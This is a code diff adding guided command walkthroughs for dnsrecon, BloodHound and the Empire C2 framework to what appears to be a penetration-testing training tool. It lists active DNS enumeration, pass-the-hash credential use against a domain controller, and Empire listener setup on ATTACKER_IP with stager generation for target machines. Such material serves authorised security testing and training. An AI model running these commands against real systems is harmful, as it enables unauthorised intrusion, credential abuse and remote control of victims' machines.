@@ -120,5 +120,101 @@ public static class GuidedToolDocs
                         C("pass-the-hash", "impacket-psexec DOMAIN/user@TARGET_IP -hashes LM:NT"),
                     }),
             }),
+
+        new GuidedTool(
+            "dnsrecon", "dnsrecon — DNS enumeration",
+            "Active DNS enumeration: standard records, zone-transfer attempts, subdomain brute-force, and " +
+            "reverse lookups. Complements RangeForge's passive Domain Intelligence with the noisy/active parts.",
+            "command -v dnsrecon",
+            "Kali: preinstalled. Otherwise: sudo apt install -y dnsrecon",
+            new List<GuidedSection>
+            {
+                new("1. Standard enumeration",
+                    "Pulls SOA, NS, MX, A/AAAA, TXT and SRV records for the domain.",
+                    new List<GuidedCommand> {
+                        C("Standard records", "dnsrecon -d TARGET.com"),
+                        C("Save results (JSON)", "dnsrecon -d TARGET.com -j /tmp/dnsrecon.json"),
+                    }),
+                new("2. Zone transfer",
+                    "Attempts an AXFR against each nameserver — an open transfer dumps the whole zone.",
+                    new List<GuidedCommand> { C("Try AXFR", "dnsrecon -d TARGET.com -t axfr") }),
+                new("3. Subdomain brute-force",
+                    "Guesses hostnames from a wordlist. SecLists' DNS lists are on Kali under /usr/share/seclists.",
+                    new List<GuidedCommand> {
+                        C("Brute-force subdomains", "dnsrecon -d TARGET.com -D /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt -t brt"),
+                    }),
+                new("4. Reverse lookups",
+                    "PTR records across a range — maps IPs back to names.",
+                    new List<GuidedCommand> { C("Reverse a CIDR", "dnsrecon -r 10.10.10.0/24") }),
+            }),
+
+        new GuidedTool(
+            "bloodhound", "BloodHound — AD attack paths",
+            "Maps Active Directory attack paths. Collect the data from Kali with bloodhound-python, then " +
+            "analyze it in the BloodHound GUI (neo4j-backed). The collection runs here; the graph lives in " +
+            "the BloodHound app.",
+            "command -v bloodhound-python",
+            "Collector: pipx install bloodhound. Analysis GUI: install BloodHound CE + neo4j separately.",
+            new List<GuidedSection>
+            {
+                new("1. Collect with credentials",
+                    "Runs against the domain controller with any valid domain creds and writes JSON zips to the " +
+                    "current directory. -c all gathers every collection method.",
+                    new List<GuidedCommand> {
+                        C("Collect (password)", "bloodhound-python -u USER -p 'PASSWORD' -d DOMAIN.local -ns DC_IP -c all"),
+                    }),
+                new("2. Collect with a hash (pass-the-hash)",
+                    "Same collection using an NT hash instead of a password.",
+                    new List<GuidedCommand> {
+                        C("Collect (hash)", "bloodhound-python -u USER --hashes :NTHASH -d DOMAIN.local -ns DC_IP -c all"),
+                    }),
+                new("3. Start the analysis backend",
+                    "BloodHound stores its graph in neo4j. Start it, then log in once at http://localhost:7474 " +
+                    "(default neo4j/neo4j — change it).",
+                    new List<GuidedCommand> { C("Start neo4j", "sudo neo4j start") }),
+                new("4. Analyze in the GUI",
+                    "Launch BloodHound, drag the collected JSON zips onto the window to import, then run a " +
+                    "pre-built query like 'Shortest Paths to Domain Admins'. The graphing happens in the GUI, " +
+                    "not this terminal.",
+                    new List<GuidedCommand> { C("Launch BloodHound", "bloodhound") }),
+            }),
+
+        new GuidedTool(
+            "empire", "Empire — C2 framework",
+            "PowerShell/Python post-exploitation C2. Start the server, connect a client, create a listener and " +
+            "a stager, then interact with agents. Empire's client is a menu-driven prompt — commands work here, " +
+            "though a full terminal or the Starkiller GUI is smoother. Overlaps RangeForge's Listeners/BeEF.",
+            "command -v powershell-empire",
+            "Kali: sudo apt install -y powershell-empire (Starkiller GUI optional).",
+            new List<GuidedSection>
+            {
+                new("1. Start the server",
+                    "Leave this running. Stop it later with the Ctrl-C button.",
+                    new List<GuidedCommand> { C("Start Empire server", "sudo powershell-empire server") }),
+                new("2. Connect the client",
+                    "From a second connection/shell, open the interactive client. The lines below are typed at " +
+                    "Empire's own prompt once the client is running.",
+                    new List<GuidedCommand> { C("Start Empire client", "sudo powershell-empire client") }),
+                new("3. Create an HTTP listener",
+                    "Inside the Empire client prompt.",
+                    new List<GuidedCommand> {
+                        C("uselistener http", "uselistener http"),
+                        C("set Host", "set Host http://ATTACKER_IP:8080"),
+                        C("execute", "execute"),
+                    }),
+                new("4. Generate a stager",
+                    "Produce a launcher for the listener, then run it on the target to get an agent.",
+                    new List<GuidedCommand> {
+                        C("usestager", "usestager multi/launcher"),
+                        C("set Listener", "set Listener http"),
+                        C("generate", "generate"),
+                    }),
+                new("5. Work with agents",
+                    "List callbacks and interact with one.",
+                    new List<GuidedCommand> {
+                        C("list agents", "agents"),
+                        C("interact", "interact AGENT_NAME"),
+                    }),
+            }),
     };
 }
